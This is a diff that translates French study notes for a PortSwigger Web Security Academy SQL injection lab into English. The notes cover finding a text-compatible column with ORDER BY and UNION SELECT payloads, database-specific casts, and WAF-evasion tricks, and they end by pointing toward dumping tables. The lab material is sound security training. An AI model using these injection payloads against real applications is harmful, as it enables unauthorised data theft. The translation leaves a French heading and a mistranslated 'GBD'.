@@ -1,18 +1,37 @@
 ---
+description: >-
+  UNION Attack to Find a Text-Compatible Column notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: database
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# UNION Attack to Find a Text-Compatible Column
 
-# Attaque UNION — trouver la colonne compatible texte
-
-### SQL injection UNION attack, finding a column containing text
+### SQL Injection UNION Attack, Finding a Column Containing Text
 
 {% embed url="https://portswigger.net/web-security/sql-injection/union-attacks/lab-find-column-containing-text" %}
 
-**Objectif :** insérer une ligne `UNION` contenant la _valeur-test_ (`PjNkGQ`) pour identifier quelle colonne accepte des chaînes, afin d’extraire ensuite des données textuelles.
+**Objective:** insert a `UNION` line containing the  test value (`PjNkGQ`) to identify which column accepts strings, then extract text data.
 
-#### 1) Confirmer le nombre de colonnes (si non déjà connu)
+#### (1) Confirm the Number of Columns (if Not Already Known)
 
-*   Tester avec `ORDER BY` incrémental :
+* Test with `ORDER BY` incremental:
 
     ```sql
     ' ORDER BY 1-- -
@@ -20,36 +39,36 @@ icon: database
     ' ORDER BY 3-- -
     ```
 
-    Quand `ORDER BY N` provoque une erreur, le nombre de colonnes est `< N`.
+When `ORDER BY N` causes an error, the number of columns is `< N`.
 
-#### 2) Injecter une ligne `UNION` contenant la valeur fournie
+#### 2) Inject a `UNION` Row Containing the Given Value
 
-*   Exemple pour **3 colonnes** :
+* Example for **3 columns**:
 
     ```sql
     ' UNION SELECT NULL, 'PjNkGQ', NULL-- -
     ```
 
-    — si la réponse affiche `PjNkGQ`, la **2ᵉ colonne** est compatible texte.
+— if the answer shows `PjNkGQ`, the **2nd column** is text compatible.
 
-#### 3) Variantes pour localiser la colonne visible
+#### 3) Variants to Locate Visible Column
 
-*   Tester la constante dans chaque position :
+* Test the constant in each position:
 
     ```sql
     ' UNION SELECT 'PjNkGQ', NULL, NULL-- -
     ' UNION SELECT NULL, NULL, 'PjNkGQ'-- -
     ```
-*   Utiliser constantes distinctes pour cartographier les colonnes visibles :
+* Use separate constants to map visible columns:
 
     ```sql
     ' UNION SELECT 'A','B','C'-- -
     ```
 
-#### 4) Gérer les erreurs de types
+#### (4) Manage Type Errors
 
-* Si `UNION` échoue pour incompatibilité de type, utiliser `NULL` pour les colonnes non textuelles ou caster la constante selon le SGBD :
-  *   **MySQL / PostgreSQL** :
+* If `UNION` fails for type incompatibility, use `NULL` for non-text columns or cast the constant according to the GBD:
+* **MySQL / PostgreSQL**:
 
       ```sql
       ' UNION SELECT NULL, CAST('PjNkGQ' AS CHAR), NULL-- -
@@ -64,13 +83,13 @@ icon: database
       ```sql
       ' UNION SELECT NULL, TO_CHAR('PjNkGQ'), NULL-- -
       ```
-* Si certaines colonnes exigent des types numériques, laisser `NULL` pour celles-ci et placer le texte uniquement dans la colonne candidate.
+* If some columns require numerical types, leave `NULL` for them and place the text only in the candidate column.
 
-#### 5) Si un WAF / filtrage bloque `UNION`
+#### 5) Si Un WAF / Filtrage Bloque `UNION`
 
-* Varier le commentaire / espacement : `-- -`, `--`, `/* ... */`.
-* Construire la chaîne via fonctions (ex. `CONCAT('P','jNkGQ')`) pour contourner une normalisation stricte.
+* Vary comment / spacing: `-- -`, `--`, `/*... */`.
+* Build the chain via functions (e.g. `CONCAT('P','jNkGQ')`) to bypass strict normalization.
 
-#### 6) Résultat attendu
+#### (6) Expected Result
 
-* La réponse contient `PjNkGQ` → colonne texte identifiée. À partir de là, construire les `UNION SELECT` pour l’énumération (tables/colonnes/dumps).
+* The answer contains `PjNkGQ` → text column identified. From there build `UNION SELECT` for enumeration (tables/columns/dumps).
